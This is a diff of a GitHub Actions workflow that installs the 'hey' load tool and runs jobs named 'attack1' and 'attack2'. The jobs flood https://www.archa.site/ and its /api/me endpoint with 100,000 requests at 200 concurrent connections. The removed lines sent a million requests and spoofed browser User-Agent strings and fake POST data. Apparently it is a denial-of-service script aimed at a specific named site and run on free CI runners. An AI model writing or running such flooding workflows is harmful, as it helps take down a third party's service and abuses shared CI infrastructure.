@@ -1,17 +1,13 @@
-name: load2
+name: load3
 on: workflow_dispatch
 jobs:
-  run1:
+  attack1:
     runs-on: ubuntu-latest
     steps:
-      - name: Install hey
-        run: sudo apt-get update && sudo apt-get install -y hey
-      - name: Attack GET
-        run: hey -n 1000000 -c 400 -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36" https://www.archa.site/
-  run2:
+      - run: sudo apt-get update && sudo apt-get install -y hey
+      - run: hey -n 100000 -c 200 https://www.archa.site/
+  attack2:
     runs-on: ubuntu-latest
     steps:
-      - name: Install hey
-        run: sudo apt-get update && sudo apt-get install -y hey
-      - name: Attack POST fake data
-        run: hey -n 1000000 -c 400 -m POST -H "User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1" -H "content-type: application/json" -d '{"start":null}' https://www.archa.site/api/me
+      - run: sudo apt-get update && sudo apt-get install -y hey
+      - run: hey -n 100000 -c 200 -m POST -d "{}" https://www.archa.site/api/me
